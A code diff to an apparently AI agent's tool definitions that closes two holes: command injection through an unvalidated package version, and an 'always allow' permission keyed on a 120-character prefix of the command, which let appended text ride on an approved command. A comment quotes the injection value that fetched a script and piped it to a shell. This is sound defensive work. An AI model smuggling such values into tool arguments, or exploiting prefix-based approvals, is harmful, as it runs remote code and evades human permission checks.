@@ -167,7 +167,13 @@ export const TOOLS: Record<string, ToolDefinition> = {
         .min(1)
         .max(120)
         .regex(/^[@a-z0-9._/-]+$/i, "not a package name"),
-      version: z.string().max(40).optional(),
+      // Same rule as the name. A version is spliced into the install command,
+      // and "1;sh -c 'curl x|sh'" used to run as written.
+      version: z
+        .string()
+        .max(40)
+        .regex(/^[\w.^~<>=*+-]+$/, "not a version")
+        .optional(),
       dev: z.boolean().optional(),
     }),
     resourcesFrom: (a) => [(a as { name: string }).name],
@@ -202,7 +208,9 @@ export const TOOLS: Record<string, ToolDefinition> = {
       required: ["command"],
     },
     operationFrom: (a) => operationForCommand(String((a as { command: string }).command)),
-    resourcesFrom: (a) => [String((a as { command: string }).command).slice(0, 120)],
+    // The whole command, not a prefix: "always allow" is keyed on this, and a
+    // 120-character prefix let an approved command carry anything appended.
+    resourcesFrom: (a) => [String((a as { command: string }).command).slice(0, 8000)],
     returnsUntrustedContent: true,
     materialArgs: ["command"],
   },
